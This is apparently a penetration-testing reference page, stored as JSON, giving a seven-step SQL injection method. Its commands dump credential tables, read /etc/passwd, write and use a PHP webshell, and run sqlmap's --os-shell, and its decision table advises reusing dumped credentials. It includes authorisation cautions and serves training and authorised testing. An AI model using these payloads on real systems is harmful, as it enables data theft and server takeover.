@@ -1,0 +1,420 @@
+{
+ "slug": "sql-injection",
+ "title": "SQL Injection — Complete Command Reference",
+ "navTitle": "",
+ "icon": "💉",
+ "sector": "web",
+ "group": "web",
+ "groupLabel": "Web Attacks",
+ "kind": "web",
+ "order": 20,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "sqli"
+ ],
+ "description": "SQL injection is the web bug with the highest ceiling: one quote in a parameter can become database read, file read, file write, or authentication bypass. Work in one direction — confirm the injection, learn the query shape, extract data in-band, and only fall back to blind techniques when the page stops showing output. Automate last, not first, so you can explain every result.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "sql-injection-detect-sql-injection",
+   "title": "Detect SQL injection",
+   "rawTitle": "Detect SQL injection",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "sql-injection-01",
+     "n": "01",
+     "title": "Probe the parameter",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/<PATH>?id=1'\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1%27\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1 AND 1=1\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1 AND 1=2\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' AND '1'='1\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' AND '1'='2\""
+      },
+      {
+       "lang": "text",
+       "code": "'\n'\n1 AND 1=1\n1 AND 1=2\n1' AND '1'='1\n1' AND '1'='2"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a database error on the bare quote, or a page that renders normally for `1=1` and breaks for `1=2`.",
+      "decision": "a pair of true/false responses differs → the parameter is injectable; go to Step 02. Only a generic error → keep the error text, it often names the DBMS. Nothing changes → test headers, cookies, and JSON bodies before giving up.",
+      "next": "Step 02.",
+      "mistake": "stopping after one quote. Numeric, string, and parenthesis contexts all behave differently; try `1)`, `1'`, `1\"`, and `1')`.",
+      "evidence": "the exact request, the true response, and the false response."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "sqli",
+     "tags": [
+      "sqli"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "sql-injection-02",
+     "n": "02",
+     "title": "Find the column count",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/<PATH>?id=1' ORDER BY 1-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' ORDER BY 5-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' UNION SELECT NULL-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' UNION SELECT NULL,NULL,NULL,NULL-- -\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`ORDER BY` succeeds up to N and errors at N+1, or `UNION SELECT` only succeeds when the column count matches.",
+      "decision": "column count known → Step 03. `ORDER BY` is filtered → use `UNION SELECT NULL` counting; it works even when errors are hidden.",
+      "next": "Step 03.",
+      "mistake": "using `--` without a trailing space or `+` in a URL. MySQL needs `-- -`, `#`, or `/* */`; MSSQL needs `--`.",
+      "evidence": "the successful column count and the comment syntax that worked."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "sqli",
+     "tags": [
+      "sqli"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "sql-injection-enumerate",
+   "title": "Enumerate",
+   "rawTitle": "Enumerate",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "sql-injection-03",
+     "n": "03",
+     "title": "Extract data in-band",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/<PATH>?id=-1' UNION SELECT 1,2,3,4-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=-1' UNION SELECT 1,@@version,user(),database()-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=-1' UNION SELECT 1,table_name,3,4 FROM information_schema.tables-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=-1' UNION SELECT 1,column_name,3,4 FROM information_schema.columns WHERE table_name='users'-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=-1' UNION SELECT 1,username,password,4 FROM users-- -\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "numbers or strings reflected in the page, then the database version, the current user, and rows from `information_schema`.",
+      "decision": "reflected columns return data → keep extracting and go to Step 07 if you need files. No reflection but the query runs → Step 04 or Step 05.",
+      "next": "Step 04, Step 05, or Step 07.",
+      "mistake": "putting the payload in a column that is not rendered. Map which of `1,2,3,4` appears before adding real queries.",
+      "evidence": "the version string, the table list, and the credential rows (redacted)."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "sqli",
+     "tags": [
+      "sqli"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "sql-injection-exploit",
+   "title": "Exploit",
+   "rawTitle": "Exploit",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "sql-injection-04",
+     "n": "04",
+     "title": "Boolean-based blind",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/<PATH>?id=1' AND SUBSTRING(database(),1,1)='a'-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' AND ASCII(SUBSTRING(database(),1,1))>77-- -\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?id=1' AND (SELECT COUNT(*) FROM users)>0-- -\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "two stable page states — one for true, one for false — that you can tell apart by length, text, or status.",
+      "decision": "the two states are reliable → automate the comparison in Step 06. The page always looks the same → Step 05.",
+      "next": "Step 05 or Step 06.",
+      "mistake": "comparing the whole page when only one element changes. Baseline the response size and diff it (`wc -c`), or grep for a marker string.",
+      "evidence": "the true/false pair and the recovered characters with the request that produced each."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "sqli",
+     "tags": [
+      "sqli"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "sql-injection-05",
+     "n": "05",
+     "title": "Time-based blind",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -w '%{time_total}\\n' -o /dev/null \"http://<TARGET_IP>/<PATH>?id=1' AND SLEEP(5)-- -\"\ncurl -sS -w '%{time_total}\\n' -o /dev/null \"http://<TARGET_IP>/<PATH>?id=1'; WAITFOR DELAY '0:0:5'-- -\"\ncurl -sS -w '%{time_total}\\n' -o /dev/null \"http://<TARGET_IP>/<PATH>?id=1' AND pg_sleep(5)-- -\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "roughly five seconds of extra latency for the injected request and no delay for the control.",
+      "decision": "the delay is repeatable → use `sqlmap` in Step 06 with `--technique=T`. Delay appears on every request → the network or a WAF is the cause, not the query.",
+      "next": "Step 06.",
+      "mistake": "trusting a single slow response. Run the control and the payload three times each; time-based results are noisy.",
+      "evidence": "the timings for payload and control, with the DBMS-specific delay function."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "sqli",
+     "tags": [
+      "sqli"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "sql-injection-06",
+     "n": "06",
+     "title": "Automate with sqlmap",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch --dbs\nsqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch -D <DATABASE> --tables\nsqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch -D <DATABASE> -T users --dump\nsqlmap -r request.txt --batch --level 3 --risk 2 --technique=BEUST\nsqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch --os-shell"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the injection type, the back-end DBMS, and the dumped rows.",
+      "decision": "sqlmap confirms a technique you already proved → good. sqlmap finds something you did not → go back to Step 01 and understand it manually before reporting it.",
+      "next": "Step 07 or credential reuse.",
+      "mistake": "letting `--os-shell` write to the target as a first test. It is state-changing; get authorisation and prefer `--file-read`.",
+      "evidence": "the sqlmap log, the DBMS, and the dumped table."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "sqli",
+     "tags": [
+      "sqli"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "sql-injection-07",
+     "n": "07",
+     "title": "Read and write files",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch --file-read=\"/etc/passwd\"\nsqlmap -u \"http://<TARGET_IP>/<PATH>?id=1\" --batch --file-write=./shell.php --file-dest=\"/var/www/html/shell.php\"\ncurl -sS \"http://<TARGET_IP>/shell.php?cmd=id\""
+      },
+      {
+       "lang": "text",
+       "code": "' UNION SELECT LOAD_FILE('/etc/passwd'),2,3,4-- -\n' UNION SELECT '<?php system($_GET[\"cmd\"]); ?>',2,3,4 INTO OUTFILE '/var/www/html/shell.php'-- -"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "the database user has `FILE` (MySQL) or the equivalent bulk/file privilege, and you know the target OS. Writing files changes the target; confirm scope first.",
+      "lookFor": "file contents in the response, or a written file that the web server executes.",
+      "decision": "read works → harvest configs and keys. Write works → upload a harmless canary, then a webshell only on an authorised target, and remove it afterwards.",
+      "next": "local enumeration from the webshell.",
+      "mistake": "guessing the webroot. Read the web server config or an error page first; `INTO OUTFILE` fails silently on a wrong path.",
+      "evidence": "the file path, the read-back, and the webshell command output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "sqli",
+     "tags": [
+      "sqli"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "sql-injection-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "Quote causes an error",
+       "Map the context (Step 01)",
+       "Assume MySQL"
+      ],
+      [
+       "True/false responses differ",
+       "UNION or boolean (Steps 02–04)",
+       "Jump straight to sqlmap"
+      ],
+      [
+       "Page shows no output",
+       "Time-based (Step 05)",
+       "Declare it unexploitable"
+      ],
+      [
+       "Column count known",
+       "UNION extract (Step 03)",
+       "Guess column names"
+      ],
+      [
+       "`FILE` privilege",
+       "Read files (Step 07)",
+       "Write to a live site unapproved"
+      ],
+      [
+       "Credentials dumped",
+       "Reuse them (Passwords page)",
+       "Stop at the dump"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "sql-injection-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`You have an error in your SQL syntax`",
+       "Quote broke the query",
+       "Good sign; adjust the comment syntax"
+      ],
+      [
+       "Every request returns the same page",
+       "Errors hidden, output not reflected",
+       "Try boolean then time-based"
+      ],
+      [
+       "`UNION` column mismatch",
+       "Wrong column count",
+       "Recount with `ORDER BY`"
+      ],
+      [
+       "`--` ignored",
+       "Missing space after the comment",
+       "Use `-- -`, `#`, or `/* */`"
+      ],
+      [
+       "sqlmap says \"not injectable\"",
+       "WAF, CSRF token, or wrong parameter",
+       "Save the request (`-r`), add cookies and headers"
+      ],
+      [
+       "Delay in every response",
+       "Network jitter or WAF throttling",
+       "Re-baseline and repeat the control"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "sql-injection-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The vulnerable URL, parameter, and the exact payload.",
+      "The injection type and back-end DBMS.",
+      "The true/false or timing proof that confirmed it.",
+      "Every table and row you extracted (redact secrets in the report).",
+      "For file access: the path, the contents, and the cleanup."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "sql-injection-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`sqlmap -hh`, `man curl`.",
+      "PortSwigger SQL injection:",
+      "OWASP WSTG, injection testing:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "sql-injection-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `sqlmap` and `curl`. No target was contacted, so every step is **Documented**. Injection syntax is DBMS dependent; Step 07 is **Advanced**, can change the target, and needs authorisation."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 7,
+ "commandCount": 9
+}
